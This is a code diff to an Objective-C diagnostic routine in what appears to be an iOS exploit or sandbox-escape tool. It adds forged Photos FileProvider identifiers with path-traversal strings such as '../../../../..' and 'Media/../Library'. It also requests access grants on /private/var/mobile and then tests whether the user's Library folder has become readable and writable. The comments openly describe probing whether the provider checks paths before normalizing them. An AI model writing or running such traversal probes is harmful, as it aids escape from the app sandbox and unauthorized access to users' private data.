@@ -3321,6 +3321,15 @@ NSDictionary *hd_diag(void) {
         [lines addObject:[NSString stringWithFormat:@"forge photos Media — %@",
                           ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
                                                        @"", @"../../../../../Media"), recType)]];
+        // The home root is the one target that would make Library reachable transitively.
+        [lines addObject:[NSString stringWithFormat:@"forge photos home — %@",
+                          ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
+                                                       @"", @"../../../../.."), recType)]];
+        // Anchored on an allowed root: tests whether the provider checks the prefix
+        // before it normalizes, rather than the resolved path.
+        [lines addObject:[NSString stringWithFormat:@"forge photos Library via Media — %@",
+                          ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
+                                                       @"", @"../../../../../Media/../Library"), recType)]];
     }
 
     NSDictionary *grant = hd_grant(@"/private/var/mobile/Library/Mobile Documents");
@@ -3335,6 +3344,7 @@ NSDictionary *hd_diag(void) {
         @"/private/var/mobile/Library",
         @"/private/var/mobile/Library/Mobile Documents",
         @"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs",
+        @"/private/var/mobile",
     ];
     for (NSString *root in roots) {
         NSDictionary *st = hd_status(root);
@@ -3349,7 +3359,8 @@ NSDictionary *hd_diag(void) {
                              @"/private/var/mobile/Library",
                              @"/private/var/mobile/Containers/Data/Application",
                              @"/private/var/containers",
-                             @"/private/var/containers/Bundle/Application"]) {
+                             @"/private/var/containers/Bundle/Application",
+                             @"/private/var/mobile"]) {
         NSDictionary *g = hd_grant(root);
         NSDictionary *st = hd_status(root);
         [lines addObject:[NSString stringWithFormat:
@@ -3357,6 +3368,13 @@ NSDictionary *hd_diag(void) {
             root, g[@"ok"], g[@"route"] ?: @"-", g[@"tokenClass"] ?: @"-",
             g[@"tokenBytes"] ?: @0, g[@"stage"] ?: @"-",
             st[@"readable"], st[@"writable"], st[@"listable"], g[@"error"] ?: @"-"]];
+    }
+    // If the home grant landed, Library is inside that tree and must now open.
+    {
+        NSDictionary *st = hd_status(@"/private/var/mobile/Library");
+        [lines addObject:[NSString stringWithFormat:
+            @"Library after home — readable=%@ writable=%@ listable=%@",
+            st[@"readable"], st[@"writable"], st[@"listable"]]];
     }
     for (NSString *line in lines) L(@"diag: %@", line);
     return @{ @"ok": @YES, @"lines": lines, @"carrierOK": @(carrierOK) };
